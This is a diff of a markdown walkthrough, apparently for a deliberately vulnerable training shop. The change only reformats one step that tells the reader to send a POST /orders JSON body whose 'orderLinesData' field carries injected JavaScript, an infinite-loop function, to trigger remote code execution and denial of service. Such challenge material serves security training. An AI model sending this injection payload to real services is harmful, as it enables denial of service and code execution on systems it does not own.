@@ -7,18 +7,18 @@
 4. Expand `POST/orders` and click on `Try it out`
 5. Create a payload that causes an infinite loop: replace the `orderLinesData` value `"(function dos() { while(true); })()"`
  - Full payload:
-   ```
-   {
-  "cid": "JS0815DE",
-  "orderLines": [
+   ```json
     {
-      "productId": 8,
-      "quantity": 500,
-      "customerReference": "PO0000001"
+    "cid": "JS0815DE",
+    "orderLines": [
+      {
+        "productId": 8,
+        "quantity": 500,
+        "customerReference": "PO0000001"
+      }
+    ],
+    "orderLinesData": "(function dos() { while(true); })()"
     }
-  ],
-  "orderLinesData": "(function dos() { while(true); })()"
-  }
    ```
 6. The infinite loop payload triggers the RCE protection mechanism
 
